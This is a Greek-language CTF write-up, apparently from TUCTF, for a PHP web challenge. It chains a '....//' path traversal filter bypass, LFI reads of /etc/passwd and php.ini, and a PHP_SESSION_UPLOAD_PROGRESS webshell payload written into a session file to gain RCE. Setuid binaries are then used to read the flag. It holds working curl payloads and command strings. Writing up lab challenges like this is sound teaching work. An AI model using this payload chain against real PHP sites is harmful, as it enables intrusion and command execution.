@@ -1,0 +1,198 @@
+================================================================
+TUCTF - "Fresh Coat" (Web, Hard) - Writeup
+Flag: TUCTF{fr3sh_c04t_s4m3_rust_776abb18}
+================================================================
+
+ΣΥΝΟΨΗ
+------
+Ο στόχος είναι ένα χειρόγραφο PHP site (χωρίς framework/plugins) με δύο
+ξεχωριστά bugs που συνδυάζονται για RCE:
+
+  1) Το print.php εκτελεί ό,τι αρχείο του δοθεί (include(), όχι απλή
+     ανάγνωση), και το path traversal filter του φιλτράρει το "../"
+     μόνο μία φορά.
+  2) Το PHP γράφει session file στον δίσκο μέσω του μηχανισμού
+     PHP_SESSION_UPLOAD_PROGRESS, χωρίς κανένα sanitization, ακόμα
+     κι αν η εφαρμογή δεν χρησιμοποιεί ποτέ $_SESSION η ίδια.
+
+Συνδυάζοντας τα δύο: γράφουμε PHP payload μέσα σε ένα session file,
+μετά το "συμπεριλαμβάνουμε" (include) μέσω του traversal bug στο
+print.php, και ο κώδικάς μας εκτελείται στον server.
+
+================================================================
+ΒΗΜΑ 1 - Recon
+================================================================
+Το site έχει τυπικές σελίδες (Home, About, Robots, Newsletter,
+Events, Sponsors, Contact) και ένα print.php που δείχνει "καθαρά"
+αντίγραφα παλιών newsletter issues:
+
+    print.php?issue=2026-11-new-site.txt
+
+Κανένα ορατό <form> πουθενά στο site (ελέγχθηκε view-source σε όλες
+τις σελίδες). Υπήρχε επίσης ένα κρυφό (display:none) link στο footer
+προς /members/roster.php, το οποίο όμως επιστρέφει απλά
+"Members only. Ask Coach Kim for the roster." - αδιέξοδο.
+
+================================================================
+ΒΗΜΑ 2 - Path traversal στο print.php
+================================================================
+Δοκιμή:
+    print.php?issue=../index.php     -> "No such issue."
+    print.php?issue=../../../../etc/passwd  -> "No such issue."
+
+Η πρώτη υποψία ήταν ότι η εφαρμογή κάνει κάτι σαν:
+    str_replace('../', '', $issue)
+
+δηλαδή αφαιρεί το "../" ΜΙΑ ΦΟΡΑ (μη αναδρομικά). Το κλασικό bypass
+είναι να βάλουμε "....//" ώστε, αφού αφαιρεθεί το μεσαίο "../", να
+μείνει ξανά ένα σωστό "../":
+
+    ....// -> (αφαίρεση ενός "../") -> ../
+
+Δοκιμή με 4x "....//" (βρέθηκε με trial & error το σωστό βάθος):
+
+    print.php?issue=....//....//....//....//etc/passwd
+
+-> Επέστρεψε κανονικά το περιεχόμενο του /etc/passwd! Μέσα βρήκαμε:
+
+    flag:x:1337:1337::/home/flag:/usr/sbin/nologin
+
+δηλαδή υπάρχει user "flag" με home /home/flag.
+
+Σημαντική παρατήρηση: όταν δοκιμάσαμε
+    print.php?issue=....//....//....//....//var/www/html/index.php
+το αποτέλεσμα ΔΕΝ ήταν ο πηγαίος κώδικας PHP, αλλά το πλήρως
+RENDERED HTML output της index.php (σαν να την επισκεπτόσουν
+κανονικά). Αυτό αποδεικνύει ότι το print.php κάνει include() στο
+αρχείο (εκτελεί τον PHP κώδικα), όχι απλό file_get_contents/readfile.
+Άρα: οτιδήποτε PHP βάλουμε σε ένα αρχείο που μπορούμε να φτάσουμε με
+αυτό το traversal, θα εκτελεστεί.
+
+================================================================
+ΒΗΜΑ 3 - Εύρεση session.save_path
+================================================================
+Αφού το include() δουλεύει, το επόμενο ζητούμενο είναι: πώς βάζουμε
+δικό μας PHP κώδικα σε ένα αρχείο στο filesystem;
+
+Hint 2 του challenge: "PHP can write a session file on a site that
+never uses sessions" -> υπαινιγμός για το γνωστό
+PHP_SESSION_UPLOAD_PROGRESS trick (βλ. Βήμα 4).
+
+Πριν προχωρήσουμε, έπρεπε να βρούμε το ΣΩΣΤΟ session save path (όχι
+το default /tmp ή /var/lib/php/sessions). Το διαβάσαμε κατευθείαν
+από το php.ini μέσω του ίδιου LFI:
+
+    print.php?issue=....//....//....//....//usr/local/etc/php/php.ini
+
+Μέσα στο αποτέλεσμα (filtered με findstr/grep για "session."):
+
+    session.save_path = "/var/lib/php/rivets"
+    ;session.upload_progress.enabled = On   (comment = default τιμή "On")
+
+Άρα: session save path = /var/lib/php/rivets (μη τυπικό, custom path
+-- γι' αυτό απέτυχαν οι πρώτες προσπάθειες με /tmp).
+
+================================================================
+ΒΗΜΑ 4 - PHP_SESSION_UPLOAD_PROGRESS -> RCE
+================================================================
+Τεχνική (γνωστή ως "PHP session upload progress" LFI-to-RCE):
+
+Όταν στέλνεις ένα multipart/form-data POST request που περιέχει ένα
+πεδίο με όνομα ακριβώς "PHP_SESSION_UPLOAD_PROGRESS" ΚΑΙ τουλάχιστον
+ένα file upload field, η PHP αυτόματα:
+  - ξεκινάει ένα session (ακόμα κι αν η εφαρμογή δεν το ζήτησε ποτέ)
+  - γράφει την ΤΙΜΗ του PHP_SESSION_UPLOAD_PROGRESS field ΩΜΗ,
+    χωρίς κανένα escaping/sanitization, μέσα στο session file
+    (sess_<PHPSESSID>) στο session.save_path
+  - αυτά τα δεδομένα παραμένουν στο αρχείο όσο διαρκεί το upload
+    (και αρκετά μετά, ανάλογα με config)
+
+Βάζοντας σαν τιμή ένα PHP payload, γράφουμε ουσιαστικά ένα "webshell"
+μέσα στο session file.
+
+Request (Windows PowerShell, curl.exe -- ΟΧΙ το built-in alias curl
+του PowerShell που δείχνει στο Invoke-WebRequest):
+
+    curl.exe -v --limit-rate 15k -b 'PHPSESSID=flagrun1' \
+      --form-string 'PHP_SESSION_UPLOAD_PROGRESS=<?php system($_GET[0]); ?>' \
+      -F 'file=@bigfile1.txt' \
+      https://<instance>/
+
+Σημειώσεις για το curl command:
+  - Χρησιμοποιούμε δικό μας, σταθερό PHPSESSID (-b) ώστε να ξέρουμε
+    ακριβώς το filename του session file (sess_flagrun1).
+  - Το --form-string (όχι -F) είναι ΑΠΑΡΑΙΤΗΤΟ για το payload, γιατί
+    το -F κάνει parsing στο ";" μέσα στην τιμή (το payload μας έχει
+    ";" στο system(...);) και το χαλάει.
+  - Το --limit-rate 15k και ένα αρκετά μεγάλο dummy file (bigfile1.txt,
+    ~5MB, φτιαγμένο με "fsutil file createnew bigfile1.txt 5242880")
+    κρατάνε το upload "ζωντανό" για αρκετά δευτερόλεπτα, δίνοντάς μας
+    παράθυρο να διαβάσουμε το session file ΠΡΙΝ γίνει cleanup.
+
+Ανάγνωση/εκτέλεση μέσω του LFI, ΕΝΟΣΩ τρέχει ακόμα το upload (σε
+δεύτερο terminal παράθυρο):
+
+    print.php?issue=....//....//....//....//var/lib/php/rivets/sess_flagrun1&0=id
+
+Αποτέλεσμα (επιβεβαίωση RCE):
+
+    upload_progress_uid=33(www-data) gid=33(www-data) groups=33(www-data)
+    |a:5:{...}
+
+Το "uid=33(www-data) gid=33(www-data) groups=33(www-data)" είναι η
+raw έξοδος της εντολής "id" -- ο κώδικάς μας εκτελέστηκε ως www-data!
+
+Σημείωση για URL encoding: μέσα στο query string, το "&" διαχωρίζει
+query parameters, οπότε αν θες redirection (2>&1) μέσα στην εντολή
+σου πρέπει να το κωδικοποιήσεις σωστά ως 2%3E%261 (όχι απλά 2%261,
+που χάνει το ">" ).
+
+================================================================
+ΒΗΜΑ 5 - Privilege escalation -> flag
+================================================================
+Δοκιμή:
+    0=cat+/home/flag           -> "Permission denied"
+    0=ls+-la+/home/flag        -> "Permission denied" (directory)
+    0=ls+-la+/home             -> δείχνει:
+         dr-x------ 1 flag flag 4096 ... flag
+
+Ο φάκελος /home/flag ανήκει στον χρήστη "flag" με δικαιώματα 700
+(μόνο ο ίδιος μπορεί να μπει) -- ο www-data δεν έχει πρόσβαση
+απευθείας.
+
+Ψάξαμε για setuid binaries (προγράμματα που τρέχουν με τα δικαιώματα
+του owner τους, ανεξαρτήτως ποιος τα καλεί):
+
+    0=find+/+-perm+-4000+-type+f+2%3E%2Fdev%2Fnull
+
+Αποτέλεσμα: ανάμεσα στα συνηθισμένα (su, passwd, mount, κλπ) υπήρχε
+ένα ΜΗ τυπικό binary:
+
+    /readflag
+
+Αυτό είναι φτιαγμένο ειδικά από τους διοργανωτές του CTF: τρέχει με
+τα δικαιώματα του "flag" user (setuid bit) και απλά τυπώνει το flag.
+Το τρέξαμε μέσω του ίδιου RCE:
+
+    0=/readflag
+
+Αποτέλεσμα:
+
+    TUCTF{fr3sh_c04t_s4m3_rust_776abb18}
+
+================================================================
+ΠΛΗΡΗΣ ΑΛΥΣΙΔΑ (TL;DR)
+================================================================
+1. print.php?issue= -> include() -> path traversal, φίλτρο "../"
+   τρέχει μόνο μία φορά -> bypass με "....//" (x4 βάθος)
+2. Βρίσκουμε το session.save_path (/var/lib/php/rivets) μέσω LFI
+   στο php.ini
+3. PHP_SESSION_UPLOAD_PROGRESS multipart trick -> γράφουμε PHP
+   payload ωμό μέσα σε session file, χωρίς κανένα filtering
+4. include() του session file μέσω του traversal bug -> RCE ως
+   www-data
+5. www-data δεν έχει πρόσβαση στο /home/flag -> βρίσκουμε setuid
+   binary /readflag -> το τρέχουμε -> flag
+
+FLAG: TUCTF{fr3sh_c04t_s4m3_rust_776abb18}
+================================================================
